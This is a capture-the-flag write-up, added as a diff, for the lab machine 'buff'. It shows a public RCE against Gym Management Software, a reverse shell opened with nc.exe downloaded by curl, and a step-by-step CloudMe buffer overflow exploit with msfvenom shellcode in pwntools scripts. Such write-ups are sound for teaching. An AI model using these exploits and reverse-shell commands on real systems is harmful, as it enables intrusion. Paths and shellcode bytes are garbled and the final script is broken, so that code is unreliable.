@@ -1,0 +1,521 @@
+---
+icon: flag
+---
+
+# buff
+
+## Enumeration
+
+I start with a nmap scan on all tcp ports of the machine
+
+```bash
+$ sudo nmap -sS -p- --open -n -Pn --min-rate=5000 10.10.10.198 -vvv
+PORT     STATE SERVICE    REASON
+7680/tcp open  pando-pub  syn-ack ttl 127
+8080/tcp open  http-proxy syn-ack ttl 127
+```
+
+visiting the port 8080 of the machine I find a "gym" website, heading to contact.php I find is a site built with Gym Management Software 1.0
+
+![Desktop View](../../.gitbook/assets/contact_php.png)
+
+## shell as shaun
+
+Searching for exploits I find an unauthenticated remote command execution for [**gym management system 1.0**](https://www.exploit-db.com/exploits/48506), I clone the script to my machine
+
+```bash
+$ searchsploit -m php/webapps/48506.py
+```
+
+and I run the script
+
+```bash
+$ ./48506.py http://10.10.10.198:8080/
+...<snip>...
+[+] Successfully connected to webshell.
+C:
+mpp\htdocs\gym�pload>
+```
+
+to upgrade the webshell to a normal shell I will download nc on the target machine.
+
+first I start a nc listener
+
+```bash
+$ rlwrap -cAr nc -lvnp 9001
+```
+
+I serve nc.exe in a web server through python
+
+```bash
+python3 -m http.server 80 
+```
+
+on the target machine I use curl to download the executable and run it
+
+```bash
+C:
+mpp\htdocs\gym�pload> curl http://10.10.14.13/nc.exe -O 
+
+
+C:
+mpp\htdocs\gym�pload> dir
+ Directory of C:
+mpp\htdocs\gym�pload
+
+20/08/2024  20:01    <DIR>          .
+20/08/2024  20:01    <DIR>          ..
+20/08/2024  19:56                53 kamehameha.php
+20/08/2024  20:01            28,160 nc.exe
+               2 File(s)         28,213 bytes
+               2 Dir(s)   7,236,259,840 bytes free
+
+C:
+mpp\htdocs\gym�pload> nc.exe -e cmd 10.10.14.13 9001 
+```
+
+and I get a shell as shaun
+
+```bash
+$ rlwrap -cAr nc -lvnp 9001
+listening on [any] 9001 ...
+connect to [10.10.14.13] from (UNKNOWN) [10.10.10.198] 49686
+Microsoft Windows [Version 10.0.17134.1610]
+(c) 2018 Microsoft Corporation. All rights reserved.
+
+C:
+mpp\htdocs\gym�pload>whoami
+whoami
+buff\shaun
+```
+
+### CloudMe buffer overflow
+
+Enumerating the home directory of "shaun" I find a CloudMe\_1112.exe file
+
+```bash
+C:�sers\shaun>tree /a /f
+tree /a /f
+...<snip>...
++---Downloads
+|       CloudMe_1112.exe
+```
+
+I also find a process listening on port 8888, by using a oneliner I can identify that is indeed CloudMe running at different intervals of time.
+
+```bash
+C:�sers\shaun>netstat -noa
+TCP    127.0.0.1:8888         0.0.0.0:0              LISTENING       1284
+
+C:�sers\shaun> for /f "tokens=5" %a in ('netstat -ano ^| findstr :8888') do wmic process where processid=%a get Caption,CommandLine
+
+C:�sers\shaun>wmic process where processid=1540 get Caption,CommandLine 
+Caption      CommandLine  
+CloudMe.exe  
+```
+
+> There are various public buffer overflow exploits for cloudme 1.11.2 in the [exploit-db](https://www.exploit-db.com/) database, but for the case of this writeup I'll explain the process of how to create a basic buffer overflow exploit.
+
+First I'll copy the cloudme executable to my machine, I will do this through a smb share
+
+1. On my linux machine
+
+```bash
+$ impacket-smbserver smbFolder `pwd` -smb2support
+```
+
+2. On the target windows machine
+
+```bash
+C:�sers\shaun\Downloads>copy CloudMe_1112.exe \10.10.14.13\smbFolder\
+```
+
+Then I import and install the executable and create a direct link to my desktop in a windows 10 virtual machine where I will use [xdbg](https://x64dbg.com/) specifically the 32 bit version x32dbg and with its respective plugin [ERC](https://github.com/Andy53/ERC.Xdbg) to debug the binary.
+
+I also import chisel on the windows\_debug machine to expose the port 8888, note that is necessary to disable windows defender in real time to make use of chisel.
+
+1. to expose the internal port first I create a chisel server on my linux machine
+
+```bash
+$ ./chisel_1.7.3_linux_amd64 server --reverse --port 1234
+```
+
+2. on the windows\_debug machine I connect the chisel client to my server
+
+```bash
+C:�sers�ser\Desktop>chisel_1.7.3_windows_amd64 client 192.168.56.1:1234 R:8888:127.0.0.1:8888
+```
+
+To import the file to xdbg I'll do the following
+
+1. go to File > Open > CloudMe.exe
+
+![Desktop View](../../.gitbook/assets/file_open.png)
+
+2. click repeatedly on the run button until the program starts
+
+![Desktop View](../../.gitbook/assets/run_button.png)
+
+Once the program starts I'll begin to write the exploit script in python.
+
+#### checking for buffer overflow
+
+First I'll send 9999 "A"s to the program to verify a buffer overflow vulnerability.
+
+```python
+#!/usr/bin/env python3
+from pwn import *
+
+def exploit():
+    
+    buffer="A" * 9999
+
+    payload = buffer
+
+    conn = remote(host,port)
+    conn.sendline(payload)
+    conn.close()
+    print("[+] Payload sent")
+    
+if __name__ == '__main__':
+    exploit()
+```
+
+```sh
+python exp.py
+```
+
+by checking the registers I confirm that it is vulnerable to buffer overflow since eip was overwritten with "A"s
+
+![Desktop View](../../.gitbook/assets/registers_1.png)
+
+Since the program has crashed I'll have to reload it, to do it I
+
+1. click on the restart button
+2. click run button repeatedly until the program starts
+
+![Desktop View](../../.gitbook/assets/buttons.png)
+
+This process will have to be repeated through all the debugging since the program will be crashing many times due to the overflow, it will be referred as **reloading the program in the debugger**.
+
+#### finding the exact length of buffer before EIP
+
+To check what is the length of junk data to send before reaching the eip I send a specially crafted pattern created with the metasploit tool pattern\_create.rb, I save the pattern to a file and with a python script I make it read from the file and send the pattern.
+
+```bash
+$ /usr/share/metasploit-framework/tools/exploit/pattern_create.rb -l 9999 > pattern
+```
+
+```python
+from pwn import *
+
+def exploit():
+    
+    with open('./pattern','r') as file:
+        buffer=file.read()
+
+    payload = buffer
+
+    conn = remote(host,port)
+    conn.sendline(payload)
+    conn.close()
+    print("[+] Payload sent")
+    
+if __name__ == '__main__':
+    exploit() 
+```
+
+I check the registers and copy the value of EIP
+
+![Desktop View](../../.gitbook/assets/registers_2.png)
+
+by quering the pattern I find that the offset is at 1052 bytes
+
+```
+$ /usr/share/metasploit-framework/tools/exploit/pattern_offset.rb -q 0x316A4230
+[*] Exact match at offset 1052
+```
+
+To prove this I send 1052 "U"s and 4 "f"s, if its correct I'll see 66666666 in the EIP register
+
+```python
+from pwn import *
+
+def exploit():
+    
+    buffer="U" * 1052
+    eip="f" * 4
+
+    payload = buffer + eip
+
+    conn = remote(host,port)
+    conn.sendline(payload)
+    conn.close()
+    print("[+] Payload sent")
+    
+if __name__ == '__main__':
+    exploit() 
+```
+
+Before running the exploit I reload cloudme.exe in the debugger.
+
+After sending the new string I verify that I have control over the EIP and can continue creating the exploit
+
+![Desktop View](../../.gitbook/assets/registers_3.png)
+
+#### looking for badchars
+
+I'll start searching for badchars that might affect the execution of the shellcode, to do this I will send a bytearray of all the characters from `�` to `xff`
+
+```python
+from pwn import *
+
+def exploit():
+    
+    buffer="U" * 1052
+    eip="f" * 4
+    
+    all_chars=("�	
+ !"#$%&'()*+,-./0123456789:;<=>?@ABCDEFGHIJKLMNOPQRSTUVWXYZ[\]^_`abcdefghijklmnopqrstuvwxyz{|}~��������������������������������������������������������������������������������������������������������������������������������")
+
+    payload = buffer + eip + all_chars
+
+    conn = remote(host,port)
+    conn.sendline(payload)
+    conn.close()
+    print("[+] Payload sent")
+    
+if __name__ == '__main__':
+    exploit() 
+    
+```
+
+before sending the bytearray I reload the program in the debugger and generate a bytearray with ERC to compare the characters.
+
+To create a bytearray with ERC
+
+1. go to the log tab in xdbg
+
+![Desktop View](../../.gitbook/assets/log_tab.png)
+
+2. on the command prompt at the bottom type `ERC --config setworkingdirectory C:�sers�ser\desktop\`
+
+![Desktop View](../../.gitbook/assets/command_prompt_1.png)
+
+3. on the command prompt at the bottom type `ERC --bytearray` this will generate two bytearray files in the working directory
+
+![Desktop View](../../.gitbook/assets/files_1.png)
+
+After doing this I'll send the bytearray to the program and will check the characters, the bytearray will be stored in ESP. To check for the array I can click on "Follow in Dump" to see the bytearray in the registers or in this case copy the value which is the address of ESP and compare it with the bytearray
+
+![Desktop View](../../.gitbook/assets/esp_1.png)
+
+* in the log tab on the command prompt at the bottom I type `ERC --compare 0x00A3AA30 C:�sers�ser\desktopytearray_1.bin` 0x00A3AA30 is the address of ESP that I copied before in "Copy Value" and the bytearray is the one generated before.
+* The result is that there are no bad chars, but just to be sure I'll remove the common bad chars such as \`�
+
+�\`
+
+![Desktop View](../../.gitbook/assets/no_bad_chars.png)
+
+new bytearray
+
+```python
+
+from pwn import *
+
+def exploit():
+    
+    buffer="U" * 1052
+    eip="f" * 4
+    
+    all_chars=("	 !"#$%&'()*+,-./0123456789:;<=>?@ABCDEFGHIJKLMNOPQRSTUVWXYZ[\]^_`abcdefghijklmnopqrstuvwxyz{|}~�������������������������������������������������������������������������������������������������������������������������������")
+
+    payload = buffer + eip + all_chars
+
+    conn = remote(host,port)
+    conn.sendline(payload)
+    conn.close()
+    print("[+] Payload sent")
+    
+if __name__ == '__main__':
+    exploit()   
+```
+
+I create another byte-array omitting those characters in ERC \`ERC --bytearray -bytes �
+
+�\` this will create another two files ByteArray\_2.txt and ByteArray\_2.bin
+
+![Desktop View](../../.gitbook/assets/erc_1.png)
+
+I reload the program in the debugger, send the new byte-array and compare the characters with ERC `erc --compare 0x00A3AA30 C:�sers�ser\desktopytearray_2.bin`
+
+everything is correct
+
+![Desktop View](../../.gitbook/assets/no_bad_chars_2.png)
+
+#### finding a return instruction
+
+I have to find an instruction that does a jmp esp so that instruction will be loaded to the eip register and make it execute the shellcode, to find a valid instruction I'll use `erc --moduleinfo -nxcompat` command to find modules that don't have nxcompat/stack execution enabled and don't have rebase
+
+![Desktop View](../../.gitbook/assets/moduleinfo_1.png)
+
+There are many modules (83) so I copy the output to a file and filter with grep the "True" string resulting in the following:
+
+```java
+$ grep -v "True" modules
+------------------------------------------------------------------------------------------------------------------------ 
+Process Name: CloudMe Modules total: 83 
+------------------------------------------------------------------------------------------------------------------------ 
+ Base          | Entry point   | Size      | Rebase   | SafeSEH  | ASLR    | NXCompat | OS DLL  | Version, Name and Path 
+------------------------------------------------------------------------------------------------------------------------ 
+ 0x400000        0x14c0          0x431000    False      False      False      False      False      C:�sers�ser\Desktop\CloudMe\CloudMe\CloudMe.exe 
+ 0x68a80000      0x1410          0x5d5000    False      False      False      False      False      5.9.0.0;C:�sers�ser\Desktop\CloudMe\CloudMe\Qt5Core.dll 
+ 0x61b40000      0x1410          0x5f6000    False      False      False      False      False      5.9.0.0;C:�sers�ser\Desktop\CloudMe\CloudMe\Qt5Gui.dll 
+ 0x69900000      0x1410          0x1c1000    False      False      False      False      False      5.9.0.0;C:�sers�ser\Desktop\CloudMe\CloudMe\Qt5Network.dll 
+ 0x6d9c0000      0x1410          0x4c000     False      False      False      False      False      5.9.0.0;C:�sers�ser\Desktop\CloudMe\CloudMe\Qt5Sql.dll 
+ 0x66e00000      0x1410          0x3d000     False      False      False      False      False      5.9.0.0;C:�sers�ser\Desktop\CloudMe\CloudMe\Qt5Xml.dll 
+ 0x6eb40000      0x1410          0x24000     False      False      False      False      False      C:�sers�ser\Desktop\CloudMe\CloudMe\libgcc_s_dw2-1.dll 
+ 0x6fe40000      0x1410          0x17e000    False      False      False      False      False      C:�sers�ser\Desktop\CloudMe\CloudMe\libstdc++-6.dll 
+ 0x64b40000      0x1410          0x1b000     False      False      False      False      False      1,;WinPthreadGC;C:�sers�ser\Desktop\CloudMe\CloudMe\libwinpthread-1.dll 
+ 0x6aa80000      0x1410          0x1b7000    False      False      False      False      False      5.9.0.0;C:�sers�ser\Desktop\CloudMe\CloudMe\platforms\qwindows.dll 
+```
+
+I'll be using the first module, first I go to symbols and click on the selected module ![Desktop View](../../.gitbook/assets/module_1.png)
+
+I right click on the start address and copy the value
+
+![Desktop View](../../.gitbook/assets/copy_start_address.png)
+
+I click on the References tab
+
+![Desktop View](../../.gitbook/assets/references_tab.png)
+
+On the command prompt I type `findall 00401000,ffe4` looking for a jmp esp address in its hexadecimal form which is FF E4
+
+![Desktop View](../../.gitbook/assets/findall_1.png)
+
+and I can use any of these instructions
+
+![Desktop View](../../.gitbook/assets/instructions_1.png)
+
+I add those instructions to the script in the eip variable.
+
+```python
+from pwn import *
+
+context(arch="i386",os="linux")
+
+def exploit():
+    
+    buffer = b"U" * 1052
+    
+    eip = p32(0x0040D7ED)
+    
+    payload = buffer + eip
+
+    conn = remote(host,port)
+    conn.sendline(payload)
+    conn.close()
+    print("[+] Payload sent")
+    
+if __name__ == '__main__':
+    exploit()    
+
+```
+
+#### creating shellcode
+
+I create a shellcode with msfvenom removing the badchars and configured to connect to my vboxnet0 interface ip (192.168.56.1) which is where I am debugging.
+
+```bash
+$ msfvenom -p windows/shell_reverse_tcp lhost=192.168.56.1 lport=9001 -b "�
+�" -f py -v shellcode EXITFUNC=thread
+```
+
+I add the generated shellcode to my exploit and add some nops to it so the program will have time to execute the shellcode
+
+```python
+from pwn import *
+
+context(arch="i386",os="linux")
+
+def exploit():
+    
+    buffer = b"U" * 1052
+    eip = p32(0x0040D7ED)
+    
+    nops = b"�" * 32
+
+    shellcode =  b""
+    shellcode += b"���t$��NJ�"
+    shellcode += b"X1ɱR1P��"
+    shellcode += b"Y�Kb�{��F"
+    shellcode += b"=wY�(�)X"
+    shellcode += b"�GH^%�׀�"
+    shellcode += b"N���j�'1R"
+    shellcode += b":0�v�`L�j��"
+    shellcode += b"H��]��_�S"
+    shellcode += b"0R�2yL~3"
+    shellcode += b"����!9�i�"
+    shellcode += b"sI2��@�p:"
+    shellcode += b"Q�b�N��"
+    shellcode += b"��A7Br�C�u"
+    shellcode += b",Q�H��j>"
+    shellcode += b"�ԟ������"
+    shellcode += b"9�fVbbT���"
+    shellcode += b"�r����c�R�"
+    shellcode += b"�!�Ā'{,�"
+    shellcode += b",D���4be^m"
+    shellcode += b"A�a��<� �i�"
+    shellcode += b"��kڒ�<�v�"
+    shellcode += b"�W��c��$�d"
+    shellcode += b"���q}�Y�"
+    shellcode += b"�+����	oR"
+    shellcode += b"��f6��$�>"
+    shellcode += b"����ݿ��?"
+    shellcode += b"���X��*�l"
+    shellcode += b"���6����"
+    shellcode += b"G��4hQM���"
+    shellcode += b"��<i�����"
+    shellcode += b"0����"
+    shellcode += b"R*���L�!"
+
+    payload = buffer + eip + all_chars
+
+    conn = remote(host,port)
+    conn.sendline(payload)
+    conn.close()
+    print("[+] Payload sent")
+    
+if __name__ == '__main__':
+    exploit()    
+```
+
+#### testing exploit locally
+
+I start a nc listener and run the exploit successfully receiving a connection
+
+```bash
+$ python exp.py
+[+] Opening connection to 127.0.0.1 on port 8888: Done
+[*] Closed connection to 127.0.0.1 port 8888
+[+] Payload sent
+```
+
+```bash
+$ nc -lnvp 9001
+listening on [any] 9001 ...
+connect to [192.168.56.1] from (UNKNOWN) [192.168.56.146] 56576
+Microsoft Windows [Versi�n 10.0.19045.4529]
+(c) Microsoft Corporation. Todos los derechos reservados.
+
+C:�sers�ser\Desktop\CloudMe\CloudMe>
+```
+
+## shell as administrator
+
+I will do the same procedure, first I will copy chisel in the target machine
+
+```shell
+C:\Windows\Temp�>copy \10.10.14.13\smbFolder
+```
